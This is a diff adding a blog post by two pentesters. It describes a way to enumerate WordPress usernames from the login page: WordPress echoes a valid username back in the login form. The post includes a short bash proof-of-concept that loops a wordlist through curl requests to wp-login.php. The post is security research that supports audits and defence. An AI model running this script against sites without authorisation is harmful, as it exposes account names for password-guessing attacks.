@@ -1,0 +1,67 @@
+---
+layout: post
+title:  "Yet Another Way to Enumerate WordPress Users through Login Page"
+date:   2022-06-20 06:06:06 +0200
+categories: cybersecurity wordpress
+thumbnail: 2022-06-20-yet-another-way-to-enumerate-wordpress-users-through-login-page
+authors: [ "Thomas FRADE", "Guillaume COQUARD" ]
+---
+
+## Introduction
+
+As a pentester, you surely already encountered some unsecure WordPress websites, and I bet you ran [WPScan](https://wpscan.com/wordpress-security-scanner){:target="_blank"} on it. You might have discovered vulnerable themes or plugins, obsolete WordPress versions and I guess you tried the user enumeration available through WPScan. However, WPScan may not be enough to perform a reliable user enumeration. Thomas (FRADE) and me have recently discovered a _new_ way to enumerate WordPress users through the login page ; a method to bypass most of the security protections that can be enabled on the WordPress login page apart from the HTTP Authentication to access this page of course. This is what today's post is about.
+
+
+## The State of Art
+
+
+WPScan gathers every known methods to enumerate WordPress users which are the following ones:
+
+1. [Author ID Brute Forcing](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/author_id_brute_forcing.rb){:target="_blank"}
+2. [Author Posts](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/author_posts.rb){:target="_blank"}
+3. [Author Sitemap](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/author_sitemap.rb){:target="_blank"}
+4. [Login Error Messages](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/login_error_messages.rb){:target="_blank"}
+5. [oEmbed API](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/oembed_api.rb){:target="_blank"}
+6. [RSS Generator](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/rss_generator.rb){:target="_blank"}
+7. [WP JSON API](https://github.com/wpscanteam/wpscan/blob/master/app/finders/users/wp_json_api.rb){:target="_blank"}
+8. [YoastSEO Author Sitemap](htthttps://github.com/wpscanteam/wpscan/blob/master/app/finders/users/yoast_seo_author_sitemap.rb){:target="_blank"}
+
+You might have noticed that the **#4** seems close to the one we're announcing today... and it is, but it's less reliable since login error messages can be disabled or changed to prevent user enumeration. And in fact, _most of the above methods are not much reliable because it exists many ways to make these attack vectors useless_.
+
+## The 9th Method
+
+During a recent pentest audit, we were looking for login usernames and we found one. But WordPress offers to display a nickname that can be different from the raw pseudo of the user and we had to verify if the username was legit or if it was a nickname. We had plenty of method to check that, the "Forgotten Password" page for example or thanks to the classic "login message errors". We did try the latter and the website being misconfigured from a security point of view, it provided us with the information we were looking for. And that's at this specific moment Thomas discovered the 9th enumeration.
+
+When you try to log in with a bad login username, WordPress reloads the login page and erase values of both username and password fields. But when you try to log in with a correct username and a bad password, WordPress only erases the password field value.
+
+In fact, when a correct username is provided, WordPress returns in the request's response the username as the username field value and that makes the whole enumeration easily feasible. And to prove it we have here a proof-of-concept of the 9th method:
+
+```bash
+# Authors: Guillaume COQUARD, Thomas FRADE
+
+url=$1      # Target URL
+users=$2    # Username list files
+tmp=/tmp/cookies
+
+# Enumerate every users of a predetermined file
+for user in $(cat "$users"); do
+    
+    # Submit through the wp-login.php the username and a generic password to trigger a failed authentication
+    response="$(curl \
+        --silent \
+        --data "log=${user}&pwd=password&wp-submit=Log+In&redirect_to=${url}/wp-admin&testcookie=1&rememberme=forever" \
+        --max-redirs 0 "${url}/wp-login.php" \
+        -c ${tmp} \
+        -b ${tmp} 2>/dev/null)"
+    
+    # Check the presence of the previously filled username in the response and especially in the input value attribute
+    presence="$(echo "${response}" | grep "value=\"${user}\"")"
+
+    # If the username is present in response then an account with this username exists in the DB
+    if [ -n "$presence" ]; then
+        echo "__ ${user} __ exists."
+    fi
+done
+```
+
+
